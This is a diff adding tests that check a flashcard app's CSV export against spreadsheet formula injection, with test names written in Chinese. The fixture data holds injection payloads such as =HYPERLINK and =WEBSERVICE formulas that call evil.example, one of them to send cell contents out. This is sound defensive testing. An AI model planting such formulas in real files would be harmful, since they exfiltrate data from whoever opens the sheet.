@@ -164,6 +164,39 @@ describe('exportCsv', () => {
   })
 })
 
+describe('匯出的檔案用試算表打開', () => {
+  const note = (expression: string, meaning: string, example = '') => (
+    { id: expression, deck_id: 'd', expression, reading: '', meaning, accent: '', example, reversed: 0, updated_at: 0, deleted: 0 } satisfies NoteRecord)
+  const notes = [
+    note('-さん', '先生、小姐'),
+    note('＋α', '再加一點'),
+    // 藏在分享牌組裡的公式,包括後面還有第二行的
+    note('犬', '=HYPERLINK("https://evil.example/?x="&A1,"點我")', '=WEBSERVICE("https://evil.example")\n第二行'),
+    // 本來就有引號的,不能被當成是匯出時加的
+    note("'-ing' 形", "'=' 等號"),
+    note("it's", '一般的字不動'),
+  ]
+
+  it('沒有一格會被當成公式', () => {
+    // 照 RFC 4180 自己拆,不經過會還原的 parseCsv
+    const cells = exportCsv(notes).slice(1).match(/"(?:[^"]|"")*"|[^,\n]+/g)!.map((c) => c.replace(/^"|"$/g, '').replaceAll('""', '"'))
+    expect(cells).toContain("'-さん")
+    expect(cells).toContain('\'=HYPERLINK("https://evil.example/?x="&A1,"點我")')
+    expect(cells.filter((c) => /^[=+\-@\t\r＝＋－＠]/.test(c))).toEqual([])
+    expect(cells).toContain("it's")
+  })
+
+  it('再匯入進來,內容和原本一樣', () => {
+    const rows = parseCsv(exportCsv(notes))
+    expect(mapRows(rows.slice(1), autoMapHeaders(rows[0])!).map((r) => [r.expression, r.meaning, r.example]))
+      .toEqual(notes.map((n) => [n.expression, n.meaning, n.example]))
+  })
+
+  it('別人的檔案開頭的引號不動', () => {
+    expect(parseCsv("單字,意思\n'-ing' 形,現在分詞")[1]).toEqual(["'-ing' 形", '現在分詞'])
+  })
+})
+
 describe('decodeCsvBytes', () => {
   it('UTF-8 照讀;Excel 存的 Big5 自動認出來', () => {
     const utf8 = new TextEncoder().encode('單字,意思\n犬,狗\n')
